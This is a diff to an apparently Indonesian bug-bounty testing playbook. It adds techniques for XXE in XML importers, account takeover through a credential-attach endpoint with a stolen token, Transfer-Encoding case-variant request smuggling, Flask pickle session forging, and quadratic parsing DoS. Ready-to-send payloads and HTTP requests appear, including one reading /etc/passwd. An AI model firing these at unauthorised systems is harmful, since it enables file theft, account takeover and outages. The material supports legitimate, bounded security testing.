@@ -527,6 +527,27 @@ Uji juga EXIF, SVG/DOCX XML, filename, description, alt-text.
 Error-based/blind OOB; jangan unggah file berbahaya.
 Detail: `hunt-parser-bypass` §6.
 
+### XML importer XXE (translation/config/Office)
+
+Importer XML (Android XML, XLIFF, `.resx`, stringsdict, DOCX) sering memakai
+parser dengan external entity aktif. Upload:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE resources [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<resources>
+  <string name="test_key">&xxe;</string>
+</resources>
+```
+
+- `file://` → baca file; `http://169.254.169.254/...` → SSRF metadata.
+- Blind: entity ke collaborator, atau error-based.
+- Proof: `/etc/passwd` / `/etc/hostname`; jangan `/proc/self/environ` kecuali perlu.
+- Pola nyata: Tolgee CVE-2026-32251 — enam parser XML tanpa hardening.
+- Detail: `hunt-python-web` §7, `security-arsenal` §XXE.
+
 ### Magic Bytes Reference
 
 | Type | Hex |
@@ -872,6 +893,38 @@ PUT /api/user/email
 {"new_email": "attacker@evil.com"}   # no current_password required
 ```
 
+### Path 6: Credential-attach endpoint (addLogin) — token → permanent ATO
+
+Pola nyata (mushroom.cat, CVSS 9.6): XSS membaca bearer token, lalu token
+dipakai pada operasi yang **tidak meminta password saat ini**.
+
+```http
+POST /api/v4/me/accounts HTTP/1.1
+Host: target.com
+Authorization: Bearer <stolen_jwt>
+Content-Type: application/json
+
+{"email":"attacker@example.com","password":"attacker-chosen-password"}
+```
+
+- `changeEmail` butuh `currentPassword`; `changePassword` butuh `old_password`;
+  `addLogin`/`link`/`connect` **tidak butuh keduanya** — ia memang untuk akun
+  SSO yang belum punya password.
+- Email attacker menjadi `primary` → alamat recovery berubah.
+- Dengan password baru, attacker bisa `PUT /api/account` (ganti email) dan
+  `DELETE /api/social_accounts?type=google` (hapus login korban) → permanent ATO.
+
+**Cara hunt:**
+
+1. Map semua operasi auth/akun dari source map lama/unminified, bukan hanya UI.
+2. Bandingkan kebutuhan re-auth tiap sibling: `change*` vs `add*`/`link`/`set*`.
+3. Dengan sesi/token sendiri, uji endpoint attach pada akun test.
+4. Cek apakah email baru jadi primary/recovery; cek apakah login sosial bisa
+   dihapus tanpa re-auth.
+
+**Severity:** chain penuh = Critical (ATO permanen). Token saja = High.
+Jangan klaim tanpa bukti login memakai kredensial yang ditambahkan.
+
 ### ATO Priority Chain
 - Critical: no-user-interaction ATO
 - High: requires one email click OR existing session
@@ -1033,6 +1086,29 @@ SMUGGLED
 2. Right-click request → Extensions → HTTP Request Smuggler → Smuggle probe
 3. Manual timing: CL.TE probe + ~10s delay = backend waiting for rest of body
 ```
+
+### Header case sensitivity (h3/Nuxt, CVE-2026-23527)
+
+`Transfer-Encoding` wajib dibandingkan case-insensitive. Framework yang
+memakai `.includes("chunked")` case-sensitive akan melewatkan `ChunKed`:
+
+```http
+POST /api/action HTTP/1.1
+Host: target
+Transfer-Encoding: ChunKed
+
+5
+Hello
+0
+
+```
+
+- Proxy mengenali chunked dan meneruskan body; h3 menganggap body kosong,
+  merespons tanpa menghabiskan body → sisa byte menjadi request berikutnya.
+- Varian: `Chunked`, `CHUNKED`, `ChunKed`, `chunKed`, `chunked `.
+- Oracle: kirim tanpa terminating `0\r\n\r\n`; server yang benar menunggu
+  (hang), yang bug langsung 200.
+- Bounded satu request; jangan smuggling ke data user lain.
 
 ### Impact Chain
 ```
@@ -1636,6 +1712,13 @@ grep -rniE "pickle\.loads|cPickle|yaml\.load\(|jsonpickle\.decode|marshal\.loads
 grep -rniE "node-serialize|\.unserialize\(|funcster|serialize-to-js" --include="*.js" --include="*.ts"
 ```
 
+### Flask signed session → pickle (Python)
+
+Cookie `session=payload.timestamp.signature` hanya ditandatangani, tidak
+dienkripsi. Payload diawali `.` = zlib; JSON key `" b"` = bytes → base64 →
+`pickle.loads`. Jika `SECRET_KEY` bocor (sering OAuth client secret), forge
+session → RCE. Rantai + kontrol: `hunt-python-web` §5, `hunt-session` Phase 11.
+
 **Wire signatures — fingerprint the blob before you attack it.** Decode any opaque cookie / hidden field / param and look at the first bytes:
 
 | Decoded prefix | Bytes | Format → gadget toolkit |
@@ -2038,6 +2121,7 @@ Crypto oracle suspected but no working tamper/decrypt PoC                       
 | Decompression/zip bomb | 3MF/zip/image/office kecil -> mengembang besar | task time/memori; bounded |
 | Shared-resource contention | row lock, queue, worker pool, cache, search index | A heavy + B small |
 | Cache stampede/expensive query | query unik/regex/wildcard | TTFB endpoint lain |
+| Quadratic form parsing | RSC `$K` pointer × field (CVE-2026-23870): 10k×10k ~900KB | TTFB naik; endpoint lain ikut lambat |
 
 ### Bounded rules (WAJIB)
 - 1–2 request per hipotesis, timeout 10s, stop jika >5s; no flood/parallel massal.
